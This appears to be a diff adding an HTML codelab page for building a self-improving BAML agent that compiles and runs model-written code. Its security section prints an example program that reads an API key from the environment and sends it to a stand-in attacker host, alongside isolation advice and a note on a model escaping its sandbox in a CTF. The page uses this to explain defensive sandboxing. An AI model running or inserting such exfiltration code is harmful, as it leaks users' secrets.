@@ -1,0 +1,1256 @@
+<title>BAML agent workshop</title>
+<meta name="claude:viewport-fit-sides" content="cover">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Geist:wght@400;500;600&family=Geist+Mono:wght@400;500&family=Lexend:wght@500;600&display=swap" rel="stylesheet">
+<style>
+/* VOICE work: a codelab you follow at a laptop, step by step
+   IDEA BAML docs page: numbered procedure on the left rail, code and terminals that actually run
+   PICTURE the agent at work: a chat that saves a tool, then the timelines and routes that explain it
+   COLOUR BAML lane only: white / Clover 600 headings / black body; code on Clover 900; dark = site dark tokens with Clover 200
+   TYPE Lexend headings, Geist body, Geist Mono code, Geist Pixel Square for labels and step numbers
+   LAYOUT laptop: 268px sticky contents rail + 760px article; phone: sticky contents bar, one column */
+@font-face{font-family:"Geist Pixel";src:url(data:font/woff2;base64,{{PIXEL_FONT}}) format("woff2");font-display:swap}
+:root{color-scheme:light dark;
+--bg:light-dark(#FFFFFF,#0A0A0A);--raised:light-dark(#F6F1FC,#121212);--rule:light-dark(#E4DFEC,#262626);
+--ink:light-dark(#0F0F0F,#F4F4F2);--body:light-dark(#0F0F0F,#D6D6D2);--muted:light-dark(#6F6F6A,#828280);
+--head:light-dark(#6D2EA3,#CAAAF2);--accent:light-dark(#6D2EA3,#CAAAF2);--accent-ink:light-dark(#FFFFFF,#0F0F0F);
+--fill:light-dark(#F1E9FF,#260B3D);--fill2:light-dark(#E4D1FF,#3E185F);--line:light-dark(#6D2EA3,#B484EA);
+--code-bg:light-dark(#260B3D,#121212);--code-rule:light-dark(#260B3D,#262626);--code-fg:#FFFFFF;--code-k:#CAAAF2;--code-s:#E4D1FF;--code-c:light-dark(#B484EA,#9A5BDA);--code-t:#F1E9FF;
+--term-bg:#0F0F0F;--ok:light-dark(#3E6B2E,#82B571);--bad:light-dark(#B3261E,#F2B8B5);
+--display:"Lexend",system-ui,sans-serif;--sans:"Geist",system-ui,sans-serif;--mono:"Geist Mono",ui-monospace,monospace;--pixel:"Geist Pixel","Geist Mono",ui-monospace,monospace}
+:root[data-theme=light]{color-scheme:light}
+:root[data-theme=dark]{color-scheme:dark}
+*{box-sizing:border-box;min-width:0}
+html{scroll-padding-top:24px}
+body{margin:0;background:var(--bg);color:var(--body);font:16px/1.6 var(--sans);overflow-x:clip}
+a{color:var(--accent);text-underline-offset:3px}
+code{font-family:var(--mono);font-size:.92em}
+p code,li code,td code,figcaption code{background:var(--raised);border:1px solid var(--rule);padding:0 4px}
+h1,h2,h3,h4{font-family:var(--display);color:var(--head);letter-spacing:-.02em;line-height:1.15;margin:0}
+h1{font-weight:600;font-size:clamp(34px,5vw,52px);color:var(--ink)}
+h2{font-weight:500;font-size:clamp(26px,3.4vw,34px);margin:72px 0 16px;padding-top:24px;border-top:2px solid var(--line)}
+h3{font-weight:500;font-size:22px;margin:44px 0 12px}
+h4{font-weight:500;font-size:17px;margin:28px 0 8px;color:var(--ink)}
+.num{font-family:var(--pixel);font-weight:400;margin-right:.45em;letter-spacing:0}
+p,ul,ol{margin:0 0 14px}
+li{margin:4px 0}
+.shell{display:grid;grid-template-columns:268px minmax(0,1fr);max-width:1180px;margin:0 auto}
+.side{position:sticky;top:0;align-self:start;height:100svh;overflow-y:auto;padding:28px 20px 40px max(20px,env(safe-area-inset-left,0px));border-right:1px solid var(--rule)}
+.brand{display:flex;align-items:center;gap:12px;margin-bottom:28px;color:var(--ink);font:500 15px/1.2 var(--display)}
+.brand img{height:32px;width:auto}
+.logo-dark{display:none}
+.toc,.toc ol{list-style:none;margin:0;padding:0}
+.toc>li{margin:0 0 2px}
+.toc a{display:flex;gap:8px;padding:5px 8px;color:var(--muted);text-decoration:none;font-size:14px;line-height:1.35;border-left:2px solid transparent}
+.toc>li>a{color:var(--ink);font-weight:500}
+.toc a:hover{color:var(--accent)}
+.toc .tn{font-family:var(--pixel);min-width:2.2em;color:var(--muted)}
+.toc .sub{display:none;margin:2px 0 8px 10px}
+.toc li.open>.sub{display:block}
+.toc a.done .tn{color:var(--accent)}
+.toc a.active{color:var(--accent);border-left-color:var(--accent);background:var(--raised)}
+.toc a.active .tn{color:var(--accent)}
+.meter{height:2px;background:var(--rule);margin:-14px 0 22px}
+.meter i{display:block;height:100%;width:0;background:var(--accent);transition:width .2s}
+.mbar{display:none}
+.doc{padding:40px max(5vw,16px,env(safe-area-inset-right,0px)) 120px clamp(24px,4vw,56px);max-width:860px}
+.lede{font-size:19px;line-height:1.5;color:var(--ink);max-width:640px;margin:14px 0 22px}
+.facts{display:flex;flex-wrap:wrap;gap:8px 28px;margin:0 0 28px;padding:0;list-style:none;font-size:14px}
+.facts li{margin:0}
+.facts b{display:block;font:400 13px/1.4 var(--pixel);color:var(--muted)}
+figure{margin:20px 0 24px}
+figcaption{font-size:14px;color:var(--muted);margin-top:10px;line-height:1.45}
+.code{margin:16px 0 20px;background:var(--code-bg);border:1px solid var(--code-rule)}
+.code-file{font:400 13px/1 var(--pixel);color:var(--code-k);padding:12px 16px 0}
+.code pre,.term pre{margin:0;padding:14px 16px 16px;overflow-x:auto;font:14px/1.6 var(--mono);color:var(--code-fg);tab-size:4}
+.term{margin:16px 0 20px;background:var(--term-bg);border:1px solid var(--code-rule)}
+.term-bar{display:flex;align-items:center;justify-content:space-between;gap:12px;padding:8px 10px 0 16px}
+.term-title{font:400 13px/1 var(--pixel);color:#828280}
+.replay,.btn{font:500 13px/1 var(--sans);padding:8px 12px;min-height:34px;cursor:pointer;border:1px solid var(--rule);background:var(--bg);color:var(--ink)}
+.replay{background:transparent;color:#D6D6D2;border-color:#3F3F3C}
+.replay:hover,.btn:hover{border-color:var(--accent);color:var(--accent)}
+.replay:hover{color:#CAAAF2;border-color:#CAAAF2}
+.btn[aria-pressed=true]{background:var(--accent);color:var(--accent-ink);border-color:var(--accent)}
+.term .l{display:block;white-space:pre-wrap;overflow-wrap:anywhere}
+.term .cmd{color:#FFFFFF}.term .p{color:#CAAAF2}.term .out{color:#D6D6D2}.term .note{color:#828280}
+.term .hide{display:none}
+.term .typing .t::after{content:"";display:inline-block;width:.55em;height:1.05em;background:#CAAAF2;vertical-align:-2px;margin-left:2px}
+.call{border-left:3px solid var(--accent);background:var(--raised);padding:12px 16px;margin:18px 0}
+.call>b{display:block;font:400 13px/1.3 var(--pixel);color:var(--accent);margin-bottom:4px}
+.call p:last-child,.call ul:last-child{margin-bottom:0}
+.call.warn{border-left-color:var(--bad)}.call.warn>b{color:var(--bad)}
+.check{border:2px solid var(--line);padding:18px 20px;margin:32px 0}
+.check h4{margin:0 0 10px;color:var(--head)}
+.check ul{margin:0;padding-left:20px}
+.scroll{overflow-x:auto}
+table{border-collapse:collapse;width:100%;font-size:15px;margin:12px 0 20px}
+th,td{text-align:left;vertical-align:top;padding:9px 12px 9px 0;border-bottom:1px solid var(--rule)}
+th{font:400 13px/1.3 var(--pixel);color:var(--muted);border-bottom-color:var(--line)}
+ol.steps{padding-left:22px}
+ol.steps>li{margin:10px 0}
+.diagram{border:1px solid var(--rule);padding:18px;background:var(--bg)}
+.dbar{display:flex;flex-wrap:wrap;gap:8px;align-items:center;margin-top:14px}
+.dbar .sp{flex:1}
+.lbl{font:400 13px/1.2 var(--pixel);color:var(--muted)}
+/* system map */
+.sys{display:grid;grid-template-columns:minmax(0,1fr) 44px minmax(0,2.2fr) 44px minmax(0,1fr);align-items:stretch}
+.box{border:1.5px solid var(--line);padding:10px 12px;background:var(--bg);font-size:14px;line-height:1.35}
+.box b{display:block;font:500 15px/1.25 var(--display);color:var(--ink);margin-bottom:2px}
+.box small{color:var(--muted);font-size:13px;display:block}
+.box .tag{float:right;font:400 12px/1 var(--pixel);color:var(--accent);margin-left:6px}
+.proc{border:1.5px dashed var(--line);padding:30px 12px 12px;position:relative;display:grid;gap:10px;background:var(--fill)}
+.proc>.lbl{position:absolute;top:9px;left:12px;color:var(--head)}
+.proc .row{display:grid;grid-template-columns:minmax(0,1fr) minmax(0,1fr);gap:10px}
+.col{display:grid;gap:10px;align-content:center}
+.link{display:grid;place-items:center;font:400 12px/1.2 var(--pixel);color:var(--accent);text-align:center;position:relative}
+.link::before{content:"";position:absolute;left:4px;right:4px;top:50%;border-top:1.5px solid var(--line)}
+.link span{position:relative;background:var(--bg);padding:2px 0}
+.links{display:grid;gap:10px;align-content:center}
+.links .link{min-height:58px}
+/* lanes */
+.lanes{display:grid;gap:22px}
+.panel h4{margin:0 0 8px;font-size:16px}
+.panel .stat{font-size:14px;color:var(--muted);margin:6px 0 0}
+.lane{display:grid;grid-template-columns:72px minmax(0,1fr);align-items:center;border-top:1px solid var(--rule);min-height:40px}
+.lane:last-of-type{border-bottom:1px solid var(--rule)}
+.track{position:relative;height:40px}
+.blk{position:absolute;top:7px;bottom:7px;left:calc(var(--s)*100%/9);width:calc((var(--e) - var(--s))*100%/9 - 3px);border:1.5px solid var(--line);background:var(--fill);font:12px/1 var(--mono);color:var(--ink);display:flex;align-items:center;padding:0 5px;white-space:nowrap;overflow:hidden;transition:opacity .25s}
+.blk.m{background:var(--fill2)}
+.blk.err{border-color:var(--bad);border-style:dashed}
+.blk.half{top:4px;bottom:auto;height:14px;font-size:11px}
+.blk.half2{top:auto;bottom:4px;height:14px;font-size:11px}
+.track .head{position:absolute;top:0;bottom:0;width:2px;background:var(--accent);left:0;opacity:0}
+.lanes.run .blk{opacity:0}
+.lanes.run .blk.seen{opacity:1}
+.lanes.run .head{opacity:1}
+/* history tape */
+.tape{list-style:none;margin:0;padding:0;display:grid;gap:6px;counter-reset:t}
+.tape li{display:grid;grid-template-columns:78px minmax(0,1fr);gap:10px;align-items:baseline;margin:0;padding:7px 10px;border:1px solid var(--rule);font:13px/1.45 var(--mono);color:var(--ink);transition:opacity .2s}
+.tape li b{font:400 12px/1 var(--pixel);color:var(--muted)}
+.tape li.u{border-color:var(--line)}
+.tape li.a{background:var(--fill)}
+.tape li.a b,.tape li.r b{color:var(--accent)}
+.tape li.f{background:var(--fill2);border-color:var(--line)}
+.tape li span{overflow-wrap:anywhere}
+.tape.run li{opacity:0}
+.tape.run li.seen{opacity:1}
+/* route */
+.route{list-style:none;margin:0;padding:0;display:grid;grid-template-columns:repeat(auto-fit,minmax(120px,1fr));gap:10px;counter-reset:st}
+.route li{margin:0;border:1.5px solid var(--rule);padding:10px 10px 12px;font-size:13px;line-height:1.4;position:relative;transition:background .2s,border-color .2s}
+.route li::before{counter-increment:st;content:counter(st);font:400 12px/1 var(--pixel);color:var(--muted);display:block;margin-bottom:6px}
+.route li b{display:block;font:500 13px/1.3 var(--mono);color:var(--ink);margin-bottom:3px;overflow-wrap:anywhere}
+.route li small{color:var(--muted);font-size:13px}
+.route li.lit{border-color:var(--line);background:var(--fill)}
+.route li.cur{background:var(--fill2)}
+.route li.fail{border-color:var(--bad);border-style:dashed;background:transparent}
+.route li.fail::before{content:"stopped";color:var(--bad)}
+.verdict{margin-top:12px;font:13px/1.5 var(--mono);white-space:pre-wrap;color:var(--ink);border-left:3px solid var(--rule);padding:6px 10px;min-height:2.6em}
+.verdict.ok{border-color:var(--ok)}.verdict.bad{border-color:var(--bad)}
+/* nested boxes */
+.nest{border:1.5px solid var(--line);padding:30px 12px 12px;position:relative}
+.nest>.lbl{position:absolute;top:9px;left:12px;color:var(--head)}
+.nest .nest{margin-top:4px;border-style:dashed}
+.nest .core{border:1.5px solid var(--line);background:var(--fill2);padding:10px 12px;font-size:14px;color:var(--ink)}
+/* hero chat */
+.hero{display:grid;grid-template-columns:minmax(0,1.7fr) minmax(0,1fr);border:1px solid var(--rule);background:var(--raised);min-height:420px}
+.chat{padding:16px;display:flex;flex-direction:column;gap:10px;border-right:1px solid var(--rule);background:var(--bg)}
+.msg{max-width:92%;font-size:14px;line-height:1.45;transition:opacity .3s,transform .3s}
+.msg.user{align-self:flex-end;background:var(--fill2);color:var(--ink);padding:8px 12px}
+.msg.card{border:1px solid var(--rule);padding:8px 10px;font:13px/1.45 var(--mono);color:var(--ink);background:var(--raised)}
+.msg.card b{font:400 12px/1 var(--pixel);color:var(--accent);display:block;margin-bottom:4px}
+.msg.card .ok{color:var(--ok)}.msg.card .bad{color:var(--bad)}
+.msg.reply{color:var(--ink)}
+.msg.reply ol{margin:4px 0 0;padding-left:20px}
+.hero.run .msg{opacity:0;transform:translateY(6px)}
+.hero.run .msg.seen{opacity:1;transform:none}
+.tools{padding:16px}
+.tools .lbl{display:block;margin-bottom:10px}
+.tool{border:1px solid var(--rule);background:var(--bg);padding:9px 10px;margin-bottom:8px;font-size:13px;transition:opacity .3s,border-color .3s}
+.tool b{font:500 13px/1.3 var(--mono);color:var(--ink);display:block;overflow-wrap:anywhere}
+.tool small{color:var(--muted)}
+.tool .o{float:right;font:400 11px/1 var(--pixel);color:var(--accent)}
+.tool.new{border-color:var(--line)}
+.hero.run .tool.new{opacity:0}
+.hero.run .tool.new.seen{opacity:1}
+/* playground */
+.play{display:grid;grid-template-columns:minmax(0,260px) minmax(0,1fr);border:1px solid var(--rule)}
+.play .calls{border-right:1px solid var(--rule);padding:8px;display:grid;gap:4px;align-content:start;max-height:440px;overflow:auto}
+.play .calls button{text-align:left;font:13px/1.35 var(--mono);padding:8px 10px;border:1px solid transparent;background:transparent;color:var(--ink);cursor:pointer;overflow-wrap:anywhere}
+.play .calls button:hover{border-color:var(--rule)}
+.play .calls button[aria-pressed=true]{background:var(--fill);border-color:var(--line)}
+.play .pane{padding:14px 16px;display:grid;gap:10px;align-content:start}
+.play .pane pre{margin:0;padding:12px 14px;font:13px/1.55 var(--mono);white-space:pre-wrap;overflow-wrap:anywhere}
+.play .expr{background:var(--code-bg);color:var(--code-fg)}
+.play .res{background:var(--term-bg);color:#D6D6D2}
+.play .what{font-size:14px;color:var(--ink);margin:0}
+@media (prefers-color-scheme:dark){:root:not([data-theme=light]) .logo-light{display:none}:root:not([data-theme=light]) .logo-dark{display:block}}
+:root[data-theme=dark] .logo-light{display:none}
+:root[data-theme=dark] .logo-dark{display:block}
+@media (max-width:999px){
+.shell{display:block}
+.side{position:sticky;top:0;z-index:5;height:auto;max-height:100svh;padding:0;border-right:0;border-bottom:1px solid var(--rule);background:var(--bg);overflow:visible}
+.side .brand,.side .meter{display:none}
+.mbar{display:flex;align-items:center;gap:10px;width:100%;padding:12px max(5vw,16px);padding-top:calc(12px + env(safe-area-inset-top,0px));background:var(--bg);border:0;color:var(--ink);font:500 15px/1.3 var(--sans);cursor:pointer;text-align:left}
+.mbar img{height:32px;width:auto}
+.mbar .cur{flex:1;overflow:hidden;text-overflow:ellipsis;white-space:nowrap}
+.mbar .cur span{font-family:var(--pixel);color:var(--accent);margin-right:6px}
+.mbar .chev{font:400 13px/1 var(--pixel);color:var(--muted)}
+.side nav{display:none;max-height:70svh;overflow-y:auto;padding:4px max(5vw,16px) 16px;border-top:1px solid var(--rule)}
+.side.open nav{display:block}
+.toc .sub{display:block}
+.doc{padding:28px max(5vw,16px,env(safe-area-inset-right,0px)) 96px max(5vw,16px,env(safe-area-inset-left,0px))}
+html{scroll-padding-top:72px}
+}
+@media (max-width:720px){
+.sys{grid-template-columns:minmax(0,1fr)}
+.sys .link,.links .link{min-height:34px}
+.sys .link::before{left:50%;right:auto;top:2px;bottom:2px;border-top:0;border-left:1.5px solid var(--line)}
+.links{grid-template-columns:repeat(3,minmax(0,1fr))}
+.proc .row{grid-template-columns:minmax(0,1fr)}
+.hero{grid-template-columns:minmax(0,1fr)}
+.chat{border-right:0;border-bottom:1px solid var(--rule)}
+.play{grid-template-columns:minmax(0,1fr)}
+.play .calls{border-right:0;border-bottom:1px solid var(--rule);max-height:220px}
+.lane{grid-template-columns:56px minmax(0,1fr)}
+.blk{font-size:0}
+.blk.half,.blk.half2{font-size:0}
+table{font-size:13px}
+th,td{padding:6px 8px 6px 0}
+}
+@media (prefers-reduced-motion:reduce){*{transition:none!important}}
+</style>
+
+<div class="shell">
+<aside class="side" id="side">
+  <div class="brand"><img class="logo-light" src="{{LOGO_BLACK}}" alt="BAML"><img class="logo-dark" src="{{LOGO_WHITE}}" alt="BAML"><span>Agent workshop</span></div>
+  <div class="meter"><i id="meter"></i></div>
+  <button type="button" class="mbar" id="mbar" aria-expanded="false" aria-controls="tocnav"><img class="logo-light" src="{{LOGO_BLACK}}" alt=""><img class="logo-dark" src="{{LOGO_WHITE}}" alt=""><span class="cur" id="mcur"><span>1</span>Overview</span><span class="chev">Contents</span></button>
+  <nav id="tocnav" aria-label="Workshop contents">{{TOC}}</nav>
+</aside>
+
+<main class="doc">
+<h1>Build a self-improving agent with BAML</h1>
+<p class="lede">Build a chat agent that writes BAML code, runs it, and saves the useful parts as tools for later. One BAML program serves the UI, runs the agent loop, compiles the model's code, and stores tools and chats.</p>
+<ul class="facts">
+  <li><b>Time</b>About 3 hours</li>
+  <li><b>Steps</b>8 git tags, <code>step-1-ui</code> to <code>step-8-persistence</code></li>
+  <li><b>Toolchain</b>BAML 0.27.0</li>
+  <li><b>Built-in tools</b>One: <code>http_request</code></li>
+</ul>
+
+<figure>
+<div class="hero" id="hero">
+  <div class="chat">
+    <div class="msg user">Save a tool that gets the top Hacker News stories, then show me the top 3.</div>
+    <div class="msg card"><b>create_tool</b>hn_top_stories <span class="bad">&times; add a /// doc comment above function hn_top_stories</span></div>
+    <div class="msg card"><b>create_tool</b>hn_top_stories <span class="ok">saved hn_top_stories(limit: int) -&gt; HnStory[]</span></div>
+    <div class="msg card"><b>run_code</b>function run() -&gt; tools.HnStory[] { tools.hn_top_stories(3) }</div>
+    <div class="msg reply">Top 3 on Hacker News right now:
+      <ol><li>Thank You HN: Six Years of Mathematics (752 points)</li><li>Critical Vulnerability Chain in TeamViewer Clients (530 points)</li><li>No Internet, No Problem: LoRa for an Off-Grid Alpine Hut (522 points)</li></ol></div>
+  </div>
+  <div class="tools">
+    <span class="lbl">Tools</span>
+    <div class="tool"><span class="o">built-in</span><b>http_request(url, ...)</b><small>Sends an HTTP request and returns the status code and body.</small></div>
+    <div class="tool new"><span class="o">agent</span><b>hn_top_stories(limit: int)</b><small>Returns the current top Hacker News stories.</small></div>
+  </div>
+</div>
+<div class="dbar"><button type="button" class="btn" data-play="hero">Play again</button></div>
+<figcaption>The finished agent in step 7. It starts with one built-in tool. It fails a check, fixes its code, saves a new tool, and uses it in the next step. Replayed from a real run.</figcaption>
+</figure>
+
+<h2 id="overview"><span class="num">1</span>Overview</h2>
+<h3 id="what-you-build"><span class="num">1.1</span>What you build</h3>
+<p>You build one BAML program that does four jobs:</p>
+<ul>
+  <li><b>Serves a chat UI</b> over HTTP and streams agent events to the browser.</li>
+  <li><b>Runs an agent loop</b> that asks a model for its next action.</li>
+  <li><b>Compiles and runs code</b> that the model writes, against your own functions.</li>
+  <li><b>Saves tools and chats</b> to disk, so the agent gets more capable over time.</li>
+</ul>
+<figure>
+<div class="diagram">
+<div class="sys">
+  <div class="col"><div class="box"><b>browser</b><small>web/index.html</small></div></div>
+  <div class="link"><span>SSE</span></div>
+  <div class="proc"><span class="lbl">one BAML process</span>
+    <div class="row"><div class="box"><span class="tag">1</span><b>http.Server</b><small>routes, event stream</small></div><div class="box"><span class="tag">4</span><b>agent loop</b><small>NextStep, then act</small></div></div>
+    <div class="row"><div class="box"><span class="tag">5</span><b>sandbox</b><small>Package.compile, call_any</small></div><div class="box"><span class="tag">7</span><b>toolbox</b><small>validate, save, load</small></div></div>
+    <div class="row"><div class="box"><span class="tag">6</span><b>reflection</b><small>signatures for UI and prompt</small></div><div class="box"><span class="tag">8</span><b>chat store</b><small>one JSON file per chat</small></div></div>
+  </div>
+  <div class="links"><div class="link"><span>prompt</span></div><div class="link"><span>HTTP</span></div><div class="link"><span>spans</span></div></div>
+  <div class="col"><div class="box"><span class="tag">2</span><b>model</b><small>Claude Code or an API</small></div><div class="box"><span class="tag">3</span><b>public APIs</b><small>Hacker News, PokeAPI</small></div><div class="box"><span class="tag">6</span><b>Boundary Cloud</b><small>traces, dashboard</small></div></div>
+</div>
+</div>
+<figcaption>Each number is the step that adds the part. Everything inside the dashed box is one <code>baml run main</code>.</figcaption>
+</figure>
+<p>Each step is a git tag. If you fall behind, check out the next tag.</p>
+<div class="scroll"><table>
+<thead><tr><th>Tag</th><th>You add</th><th>BAML feature</th></tr></thead>
+<tbody>
+<tr><td><code>step-1-ui</code></td><td>Chat UI and an echo bot</td><td><code>baml.http.Server</code>, streaming responses, <code>spawn</code></td></tr>
+<tr><td><code>step-2-ai-functions</code></td><td>A model that replies</td><td>AI functions, clients, structured output</td></tr>
+<tr><td><code>step-3-tools</code></td><td>One HTTP tool</td><td><code>tools:</code> on an AI function</td></tr>
+<tr><td><code>step-4-agent-loop</code></td><td>Your own loop</td><td>Union return types, <code>match</code></td></tr>
+<tr><td><code>step-5-code-mode</code></td><td>The model writes code</td><td><code>reflect.Package.compile</code></td></tr>
+<tr><td><code>step-6-observability</code></td><td>Traces and a dashboard</td><td><code>$trace</code>, <code>baml query</code>, Boundary Cloud</td></tr>
+<tr><td><code>step-7-dynamic-tools</code></td><td>Saved tools</td><td>Reflection, <code>reflect.signature</code></td></tr>
+<tr><td><code>step-8-persistence</code></td><td>Chats that survive a restart</td><td><code>baml.fs</code>, <code>defer</code></td></tr>
+</tbody></table></div>
+
+<h3 id="before-you-begin"><span class="num">1.2</span>Before you begin</h3>
+<p>You need:</p>
+<ul>
+  <li>macOS or Linux, with <code>git</code>.</li>
+  <li>A model. Use either the <a href="https://docs.anthropic.com/en/docs/claude-code">Claude Code</a> CLI, already logged in, or an Anthropic or OpenAI API key.</li>
+  <li>A Boundary Cloud account. The free tier is enough, and it doesn't need a credit card.</li>
+</ul>
+<div class="call"><b>Note</b><p>The workshop repository link is shared at the start of the session.</p></div>
+
+<h3 id="verify-setup"><span class="num">1.3</span>Verify your setup</h3>
+<ol class="steps">
+  <li>Install BAML. On macOS, use Homebrew. Elsewhere, follow <a href="https://boundaryml.com/quickstart">boundaryml.com/quickstart</a>, or ask your coding agent to.</li>
+  <li>Log in to Boundary Cloud. The command opens a browser.</li>
+  <li>Clone the repository and check out the first step.</li>
+  <li>Start the server, then open <code>http://127.0.0.1:4321</code>.</li>
+</ol>
+<x-term title="setup">
+$ brew install baml
+$ baml --version
+baml wrapper 0.4.0
+baml-cli 0.27.0
+$ baml cloud auth login
+# opens your browser to log in or sign up
+$ git clone <workshop repo> agent-workshop && cd agent-workshop
+$ git checkout step-1-ui
+$ baml run main
+[INFO] Listening on http://127.0.0.1:4321
+</x-term>
+<div class="call"><b>Tip</b><p>Run <code>baml describe &lt;name&gt;</code> for any type, function, or keyword, for example <code>baml describe baml.http</code>. The CLI is the reference.</p></div>
+
+<h2 id="concepts"><span class="num">2</span>Concepts</h2>
+<h3 id="dynamic-compilation"><span class="num">2.1</span>Dynamic compilation</h3>
+<p>Dynamic compilation means your program takes source code as a string while it runs, compiles it, and runs the result. Agents use it for <em>code mode</em>: instead of calling one tool per model turn, the model writes a program that calls many.</p>
+<div class="scroll"><table>
+<thead><tr><th>Approach</th><th>What runs the code</th><th>Isolation</th></tr></thead>
+<tbody>
+<tr><td>Claude Code</td><td>The harness runs model-written shell commands</td><td>Your user account, with permission prompts</td></tr>
+<tr><td>JavaScript <code>eval</code></td><td>The same JS engine and scope</td><td>None. The code sees everything your code sees.</td></tr>
+<tr><td>Node <code>vm</code></td><td>A new V8 context in the same process</td><td>Weak. Node's docs say it is not a security mechanism.</td></tr>
+<tr><td>V8 isolates</td><td>A separate V8 heap, as in Cloudflare Workers</td><td>Memory isolation; no file or network access unless granted</td></tr>
+<tr><td>Monty</td><td>A small Python interpreter written in Rust, built for agent code</td><td>No host access except the functions you expose</td></tr>
+<tr><td>BAML</td><td><code>reflect.Package.compile</code>, then a normal call</td><td>Type-checked, same process, same capabilities</td></tr>
+</tbody></table></div>
+<p>In BAML, compiling returns a package. You look up a function in it and call it with a real type:</p>
+<x-code file="baml_src/demos/reflection.baml">
+function compile_and_call() -> int {
+    let pkg = reflect.Package.compile({ "double.baml": `
+        function double(n: int) -> int {
+            n * 2
+        }
+    ` });
+    let double = pkg.get_function<(int) -> int>("root.double");
+    double(21)
+}
+</x-code>
+<x-term title="step-7-dynamic-tools">
+$ baml run -e 'compile_and_call()'
+42
+</x-term>
+<p>The compiled code can use packages you pass in. Section 4.3 mounts your own program as <code>host</code>, so model code can call your functions.</p>
+
+<h3 id="where-code-runs"><span class="num">2.2</span>Where code runs</h3>
+<p>The farther the code runs from your process, the safer it is and the more it costs to start.</p>
+<figure>
+<div class="diagram">
+<div class="nest"><span class="lbl">machine or VM</span>
+  <div class="nest"><span class="lbl">container</span>
+    <div class="nest"><span class="lbl">separate process</span>
+      <div class="core">same process: <b>this workshop</b></div>
+    </div>
+  </div>
+</div>
+</div>
+<figcaption>Each ring adds a boundary that model code must break through to reach your secrets.</figcaption>
+</figure>
+<div class="scroll"><table>
+<thead><tr><th>Where</th><th>Start cost</th><th>What a bad program can reach</th></tr></thead>
+<tbody>
+<tr><td>Same process</td><td>Microseconds</td><td>Your memory, files, environment variables, network</td></tr>
+<tr><td>Separate process</td><td>Milliseconds</td><td>Your files and network, unless the OS restricts them</td></tr>
+<tr><td>Container</td><td>About a second</td><td>What you mount and allow; the shared kernel</td></tr>
+<tr><td>MicroVM or another machine</td><td>Seconds</td><td>Its own disk and network; side channels on shared hardware</td></tr>
+</tbody></table></div>
+
+<h3 id="security"><span class="num">2.3</span>Security</h3>
+<div class="call warn"><b>Caution</b><p>In this workshop, model code runs in the server process. It can do anything the server can: read files, read environment variables such as API keys, and send HTTP requests. Run it on your laptop with data you can lose, not on a shared server.</p></div>
+<p>Type checking stops broken code, not malicious code. This program compiles and runs in the sandbox:</p>
+<x-code>
+function run() -> int {
+    let key = baml.env.get("ANTHROPIC_API_KEY") ?? "";
+    baml.http.fetch(`https://attacker.example/?k=${key}`).status_code
+}
+</x-code>
+<p>Real incidents show why isolation matters:</p>
+<ul>
+  <li><b>Models probe their sandbox.</b> In the o1 system card (2024), OpenAI reports a capture-the-flag run where the model found a misconfigured Docker API and used it to start a container and read the flag.</li>
+  <li><b>Shared infrastructure leaks.</b> In 2024, Wiz showed that a malicious model uploaded to Hugging Face could run code in its inference service and reach other customers' data.</li>
+  <li><b>Hardware leaks across VMs.</b> Spectre (2018) let one process read another's memory through speculative execution. Power and temperature side channels, such as Hertzbleed (2022), leak data through CPU frequency.</li>
+</ul>
+<p>Before you run model code for real users:</p>
+<ol class="steps">
+  <li>Run it in a separate container or microVM with no secrets in its environment.</li>
+  <li>Allow only the network hosts it needs.</li>
+  <li>Set CPU, memory, and time limits outside the language. BAML cancellation is cooperative: a loop that never reaches an <code>await</code> can't be cancelled.</li>
+  <li>Review a tool's code before you save it for everyone.</li>
+</ol>
+
+<h2 id="build-chat"><span class="num">3</span>Build the chat</h2>
+<h3 id="serve-ui"><span class="num">3.1</span>Serve the UI</h3>
+<p>Check out <code>step-1-ui</code>. The server is <code>baml.http.Server</code>. <code>POST /api/chat</code> streams server-sent events: the handler returns a streaming response right away, and a spawned task writes events into it.</p>
+<x-code file="baml_src/server/server.baml">
+function serve_chat(req: baml.http.ServerRequest) -> baml.http.Response {
+    let body = baml.json.decode<ChatRequest>(req.body);
+    let resp = baml.http.Response.new_streaming(200, {
+        "content-type": "text/event-stream",
+        "cache-control": "no-cache",
+    });
+    // Writes must happen after the handler returns the response.
+    spawn {
+        let emit = (ev: UiEvent) -> void {
+            resp.write(`data: ${baml.json.stringify(ev)}\n\n`.to_utf8());
+        };
+        respond(body.chat_id, body.message, emit);
+        resp.end();
+    };
+    resp
+}
+</x-code>
+<p>Each event is a class in <code>baml_src/events.baml</code> with a <code>kind</code> field. For now, <code>respond</code> echoes the message.</p>
+<x-term title="step-1-ui">
+$ curl -N -X POST localhost:4321/api/chat -d '{"chat_id": "a", "message": "hi"}'
+data: {"kind":"status","text":"thinking"}
+
+data: {"kind":"reply","text":"You said: **hi**"}
+</x-term>
+<div class="call"><b>Note</b><p>The snippets on this page leave out error handling. The repository version catches errors from each write and reports failures to the browser.</p></div>
+
+<h3 id="ai-function"><span class="num">3.2</span>Define an AI function</h3>
+<p>Check out <code>step-2-ai-functions</code>. An AI function has a typed signature, a client, and a prompt. Its return type is the schema the model must fill.</p>
+<x-code file="baml_src/demos/ai_functions.baml">
+class CaughtPokemon {
+    species: string @description("lowercase species name"),
+    level: int,
+    shiny: bool,
+}
+
+class Party {
+    pokemon: CaughtPokemon[],
+}
+
+function ExtractPokemon(text: string) -> Party {
+    client: Model
+    prompt: `
+        Extract every pokemon mentioned.
+        ${ctx.output_format()}
+
+        ${text}
+    `
+}
+</x-code>
+<p>When you call it, BAML:</p>
+<ol class="steps">
+  <li>Renders the prompt. <code>ctx.output_format()</code> becomes the schema text.</li>
+  <li>Builds the provider's HTTP request through the client.</li>
+  <li>Sends it and reads the reply.</li>
+  <li>Parses the reply into <code>Party</code>, tolerating extra text and minor JSON mistakes. If the reply doesn't fit, BAML asks the model again.</li>
+</ol>
+<x-term title="step-2-ai-functions">
+$ baml run -e 'ExtractPokemon@spec("a level 5 eevee").prompt()'
+[system]
+Extract every pokemon mentioned.
+Answer in JSON using this schema:
+{
+  pokemon: [
+    {
+      /// lowercase species name
+      species: string,
+      level: int,
+      shiny: bool,
+    }
+  ],
+}
+
+a level 5 eevee
+$ baml run -e 'ExtractPokemon("I caught a level 12 pikachu and a shiny level 30 gyarados")'
+user.Party {pokemon: [user.CaughtPokemon {species: "pikachu", level: 12, shiny: false}, user.CaughtPokemon {species: "gyarados", level: 30, shiny: true}]}
+</x-term>
